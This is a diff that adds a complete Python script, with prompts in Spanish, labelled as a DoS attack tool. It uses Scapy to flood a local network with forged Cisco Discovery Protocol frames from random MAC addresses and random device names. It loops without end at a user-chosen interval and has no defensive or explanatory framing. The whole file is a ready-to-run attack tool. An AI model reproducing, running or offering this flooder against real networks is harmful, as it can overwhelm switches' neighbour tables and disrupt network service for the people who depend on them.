@@ -1,0 +1,98 @@
+#!/usr/bin/env python3
+
+from scapy.all import Ether, LLC, SNAP, Raw, sendp, RandMAC
+import struct
+import random
+import time
+import sys
+import os
+
+
+def verificar_root():
+    if os.geteuid() != 0:
+        print("[!] Requiere root. Usa: sudo python3 cdp_dos.py")
+        sys.exit(1)
+
+
+def calcular_checksum(datos):
+    if len(datos) % 2 != 0:
+        datos += b'\x00'
+    acumulado = sum(struct.unpack("!%dH" % (len(datos) // 2), datos))
+    while acumulado >> 16:
+        acumulado = (acumulado & 0xFFFF) + (acumulado >> 16)
+    return (~acumulado) & 0xFFFF
+
+
+def construir_paquete_cdp():
+    nombre = f"SW-{random.randint(10000, 99999)}".encode()
+    tlv_nombre = b'\x00\x01' + struct.pack("!H", len(nombre) + 4) + nombre
+    tlv_puerto = b'\x00\x03\x00\x16GigabitEthernet0/1'
+    tlv_capacidad = b'\x00\x04\x00\x08\x00\x00\x00\x01'
+    cabecera = b'\x02\xb4\x00\x00'
+    cuerpo = cabecera + tlv_nombre + tlv_puerto + tlv_capacidad
+    checksum = calcular_checksum(cuerpo)
+    payload = cuerpo[:2] + struct.pack("!H", checksum) + cuerpo[4:]
+    return payload
+
+
+def construir_trama(payload_cdp):
+    return (
+        Ether(src=RandMAC(), dst="01:00:0c:cc:cc:cc") /
+        LLC(dsap=0xaa, ssap=0xaa, ctrl=3) /
+        SNAP(OUI=0x00000c, code=0x2000) /
+        Raw(load=payload_cdp)
+    )
+
+
+def lanzar_ataque(interfaz, intervalo):
+    print()
+    print(f"[*] Interfaz  : {interfaz}")
+    print(f"[*] Intervalo : {intervalo}s entre paquetes")
+    print(f"[*] Destino   : 01:00:0c:cc:cc:cc (Cisco CDP multicast)")
+    print()
+    print("[*] Ctrl+C para detener.")
+    print()
+
+    contador = 0
+
+    try:
+        while True:
+            payload = construir_paquete_cdp()
+            trama = construir_trama(payload)
+            sendp(trama, iface=interfaz, verbose=False)
+            contador += 1
+            print(f"\r[+] Tramas CDP enviadas: {contador}", end="", flush=True)
+            time.sleep(intervalo)
+
+    except KeyboardInterrupt:
+        print(f"\n\n[*] Ataque detenido. Total enviadas: {contador}")
+
+
+def menu():
+    print("=" * 50)
+    print("      ATAQUE DoS - INUNDACION CDP")
+    print("=" * 50)
+    print()
+
+    interfaz = input("[?] Interfaz de red (ej: eth0): ").strip() or "eth0"
+
+    while True:
+        try:
+            intervalo = float(input("[?] Intervalo entre paquetes en seg (ej: 0.05): ").strip() or "0.05")
+            if intervalo >= 0:
+                break
+            print("[!] Debe ser mayor o igual a 0.")
+        except ValueError:
+            print("[!] Ingresa un numero valido.")
+
+    return interfaz, intervalo
+
+
+def main():
+    verificar_root()
+    interfaz, intervalo = menu()
+    lanzar_ataque(interfaz, intervalo)
+
+
+if __name__ == "__main__":
+    main()
